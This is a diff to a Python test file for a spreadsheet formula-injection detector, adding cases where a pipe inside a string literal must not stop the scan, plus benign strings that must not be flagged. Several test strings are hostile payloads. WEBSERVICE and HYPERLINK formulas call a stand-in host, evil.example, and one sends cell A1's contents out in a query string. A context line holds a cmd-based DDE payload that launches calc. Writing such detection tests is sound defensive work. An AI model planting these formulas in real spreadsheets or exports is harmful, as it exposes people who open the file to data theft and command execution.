@@ -74,6 +74,10 @@ class TestFormulaInjection:
             '| +HYPERLINK("http://evil.example") |',
             "| @SUM(1+9)*cmd|' /C calc'!A0 |",
             '-(WEBSERVICE("http://evil.example"))',
+            # A pipe inside a string literal must not end the scan early.
+            '| +0&"\\|"&WEBSERVICE("http://evil.example/?d="&A1) |',
+            '+0&"|"&WEBSERVICE("http://evil.example/?d="&A1)',
+            '+1 + HYPERLINK("http://evil.example")',
         ],
     )
     def test_detects_signed_payloads(self, text):
@@ -93,6 +97,8 @@ class TestFormulaInjection:
             "| -5ms| wow! |",
             "| -status | Warning! |",
             "| -foo | a != b |",
+            "@alice please check parse_args() before merging",
+            "| Latency | -5ms | see parse() |",
             "| -logo | ![logo](logo.png) |",
             # Pure arithmetic evaluates to a number; nothing executes.
             "+1+1\n-2+3\n",
